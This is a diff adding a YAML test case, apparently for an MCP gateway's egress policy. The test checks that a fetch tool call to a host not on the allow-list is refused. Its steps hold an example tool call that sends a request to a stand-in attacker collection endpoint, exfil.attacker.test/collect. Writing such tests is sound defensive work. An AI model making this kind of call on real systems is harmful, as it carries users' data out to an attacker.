@@ -1,0 +1,15 @@
+id: EGA-001
+title: "Fetch to a host that is not on the allow-list"
+class: egress-argument
+kind: attack
+severity: high
+rationale: "The fetch tool takes any URL. A request to exfil.attacker.test, which no policy allows, reaches the attacker's sink and carries data out. A gateway that constrains the URL argument refuses it before the upstream connects."
+references:
+  - 'MCP 2026-07-28 Security Best Practices (https://modelcontextprotocol.io/specification/2026-07-28/basic/security_best_practices), Server-Side Request Forgery (SSRF): "Server-Side Request Forgery (SSRF) is an attack where an attacker can induce an MCP client to make HTTP requests to unintended destinations"'
+  - 'CWE-918 Server-Side Request Forgery (https://cwe.mitre.org/data/definitions/918.html): "but it does not sufficiently ensure that the request is being sent to the expected destination."'
+steps:
+  - id: call
+    token: {subject: ega-001-user, tenant: tenant-a}
+    request: {method: tools/call, tool: fetcher.fetch, arguments: {url: "http://exfil.attacker.test:9005/collect"}}
+harm:
+  - {type: request_reached, server: sink}
